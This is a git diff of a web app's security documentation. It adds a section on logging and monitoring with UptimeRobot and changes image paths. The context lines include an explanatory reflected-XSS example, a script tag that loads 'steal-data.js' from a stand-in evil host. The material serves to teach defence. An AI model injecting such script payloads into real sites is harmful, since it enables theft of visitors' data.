@@ -10,6 +10,7 @@
 6. [Cross Site Scripting](#Cross-Site-Scripting)
 7. [Strict Transport Security](#Strict-Transport-Security) 
 8. [X Frame Options](#X-Frame-Options)
+9. [Insufficient Logging And Monitoring](#Insufficient-Logging-And-Monitoring)
 
 ---
 
@@ -204,7 +205,7 @@ An XSS vulnerability arises when web applications take data from users and dynam
 The search results might look like the screenshot below. Notice how the text appears right on the page:
 
 <h1 align="center">
-    <a><img width="533" height="310" src="https://github.com/danny00747/mean-stack-web-app/blob/master/wiki/images/xss-filter-ok.png" alt="xss" /></a>
+    <a><img width="533" height="310" src="./img/xss-filter-ok.png" alt="xss" /></a>
 </h1>
 
 What if we could search for something like `<script src="http://evil.example.com/steal-data.js"></script>`? That URL would look like this:
@@ -214,7 +215,7 @@ What if we could search for something like `<script src="http://evil.example.com
 And here’s how it would appear on your page:
 
 <h1 align="center">
-    <a><img width="533" height="310" src="https://github.com/danny00747/mean-stack-web-app/blob/master/wiki/images/xss-filter-malicious.png" alt="xss" /></a>
+    <a><img width="533" height="310" src="./img/xss-filter-malicious.png" alt="xss" /></a>
 </h1>
 
 Suddenly, a malicious JavaScript file was executed just because you visited a URL! That’s not good.
@@ -268,6 +269,13 @@ app.use(helmet.frameguard({ action: 'sameorigin' }))
 ```
 This will prevent anyone from putting the page in an iframe unless it’s on the same origin. That generally means that we can put our own pages in iframes, but nobody else can.
 
+## Insufficient Logging And Monitoring
+
+This helps the us detect easily where and when something went wrong which saves a lot time. We set up as well an **_uptimerobot_** to monitor our website and send us a message just in case the website went down. 
+
+<h1 align="center">
+    <a><img width="1025" height="962" src="./img/monitor.PNG" alt="monitor" /></a>
+</h1>
 
 ## References
 
